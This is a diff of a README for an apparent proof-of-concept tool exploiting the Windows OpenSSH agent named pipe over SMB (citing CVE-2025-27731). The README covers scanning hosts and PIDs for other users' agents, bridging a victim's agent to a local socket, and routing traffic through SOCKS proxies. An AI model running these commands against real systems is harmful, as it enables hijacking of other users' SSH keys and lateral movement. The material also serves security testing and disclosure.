@@ -12,7 +12,7 @@ An unrelated patch for CVE-2025-27731 addresses this issue by introducing `PIPE_
 The tool has two modes:
 
 - `analyze` authenticates to SMB and opens the agent named pipe using PID 4. Add `--find-users` to scan for accessible agent identities.
-- `exploit` opens one known PID and uses the accessible agent to authenticate to an SSH destination.
+- `exploit` opens one known PID and exposes its SSH agent through a local Unix socket.
 
 Credentials are positional and must appear before the flags. Quote the entire `DOMAIN\user:password` value.
 
@@ -30,22 +30,27 @@ Check multiple hosts:
   --hosts hosts.txt
 ```
 
-The default check opens the pipe once with PID 4 and prints one result per host:
+The default check opens the pipe once with PID 4 and prints a review line and result for each host:
 
 ```text
-[+] WIN01.EXAMPLE.TEST: vulnerable
-[-] WIN02.EXAMPLE.TEST: not vulnerable
+-> Reviewing WIN01.EXAMPLE.TEST as EXAMPLE\user for openssh-ssh-agent named pipe
+[+] Vulnerable
+
+-> Reviewing WIN02.EXAMPLE.TEST as EXAMPLE\user for openssh-ssh-agent named pipe
+[-] Not Vulnerable
+
+-> Reviewing WIN03.EXAMPLE.TEST as EXAMPLE\user for openssh-ssh-agent named pipe
+[-] WIN03.EXAMPLE.TEST: Timed out while opening the OpenSSH agent named pipe. The per-target timeout was 3m.
 ```
 
-`vulnerable` means the agent pipe accepted a remote SMB open. `not vulnerable` means the check did not establish remote access. Add `--debug` to see connection, authentication, pipe, and scan details, including why a check failed. The quick check does not establish that another user's keys are available.
+`vulnerable` means the agent pipe accepted a remote SMB open. `not vulnerable` means SMB explicitly reported the pipe missing or denied the pipe open. DNS, authentication, connection, timeout, busy-pipe, and unexpected failures explain which operation failed and include the reported error. Add `--debug` for the full sequence of steps. A later user-scan failure retains the vulnerable result and prints an additional error line. The quick check does not establish that another user's keys are available.
 
 Add `--find-users` to search `4-10000` in steps of four, reusing the same authenticated SMB session:
 
 ```sh
 ./ssh-poc analyze 'EXAMPLE\user:password' \
   --host WIN01.EXAMPLE.TEST \
-  --find-users \
-  --debug
+  --find-users
 ```
 
 Change the range with `--scan-pids`, which requires `--find-users`:
@@ -59,7 +64,7 @@ Change the range with `--scan-pids`, which requires `--find-users`:
   --timeout 30m
 ```
 
-With `--debug`, results include the accessible username, PID, and a ready-to-run exploit command. `--json` also includes any discovered users. Usernames are inferred from agent-key comments; successful SSH authentication confirms that the key works for the destination.
+When users are found, terminal results always include the accessible username, PID, and a ready-to-run exploit command. `--debug` adds connection steps and live scan progress. `--json` includes discovered users without printing credential-bearing shell commands. Usernames are inferred from agent-key comments; successful SSH authentication confirms that the key works for the destination.
 
 ## Exploitation
 
@@ -68,33 +73,25 @@ Use a PID returned by `analyze --find-users`:
 ```sh
 ./ssh-poc exploit 'EXAMPLE\user:password' \
   --host WIN01.EXAMPLE.TEST \
-  --target-host WIN01.EXAMPLE.TEST \
   --pid 2500
 ```
 
-This opens an interactive SSH terminal. To run one command:
+The bridge stays in the foreground and prints the agent's user, PID, socket path, and one command to use it from another terminal:
 
 ```sh
-./ssh-poc exploit 'EXAMPLE\user:password' \
-  --host WIN01.EXAMPLE.TEST \
-  --target-host WIN01.EXAMPLE.TEST \
-  --pid 2500 \
-  --command whoami
+export SSH_AUTH_SOCK=/tmp/ssh-poc-EXAMPLE/EXAMPLE_admin-2500.sock
 ```
 
-`--host` identifies the Windows machine providing the agent. `--target-host` identifies the SSH server that accepts the key; it can be a different machine.
+Use the exact path printed by the tool. Standard SSH clients can then use the socket for identity and signing requests. Choose the destination and login account in your SSH client. The tool performs no automatic SSH login. Missing or ambiguous key comments are displayed as `Unkown User`. Stop the bridge with Ctrl-C to remove its socket.
 
-The SSH username is inferred from the agent's key comments. Override it with `--ssh-user 'EXAMPLE\admin'` if the comments are missing, ambiguous, or name a different login account.
-
-Exploit mode does not scan PIDs.
+Exploit mode does not scan PIDs. `--socket PATH` chooses a specific socket path; an existing file or socket is never overwritten.
 
 # Additional Options
 
-- `--ssh-port PORT` changes the SSH destination port from `22`.
-- `--host-key SHA256:...` pins the SSH server's host key. Without it, the presented fingerprint is printed and accepted.
-- `--timeout 3m` sets the timeout per target. Interactive sessions have no time limit after the SSH session opens.
-- `--json` produces one JSON result per analyzed host.
-- `--debug` shows detailed analysis progress, errors, users, and exploit commands.
+- `--socket PATH` chooses the Unix socket used by exploit mode.
+- `--timeout 3m` sets the timeout per target or bridge startup. A running bridge has no time limit.
+- `--json` produces one JSON result per analyzed host, including `outcome` (`vulnerable`, `not_vulnerable`, or `error`), the failure stage, and any error message. A deadline failure also includes `timeout_stage`, identifying the operation that was in progress.
+- `--debug` shows detailed analysis steps, errors, and live scan progress.
 - `NO_COLOR=1` disables colored output.
 - `--help` shows all available options.
 
@@ -140,7 +137,7 @@ Both modes accept `--socks`:
 
 - `socks5://` resolves destination names in the tool.
 - `socks5h://` passes destination hostnames to the proxy for resolution.
-- SMB, SSH, Kerberos, and DNS traffic use the proxy. Kerberos and DNS use TCP.
+- SMB, Kerberos, and DNS traffic use the proxy. Kerberos and DNS use TCP. Configure any proxy needed by your separate SSH client in that client.
 - `--ns` controls DNS lookups performed by the tool. With `socks5h`, ordinary destination names are resolved by the proxy.
 - The proxy's own hostname uses the system resolver.
 - Proxy authentication is supported: `socks5h://user:password@proxy:1080`. URL-encode reserved characters in the username or password.
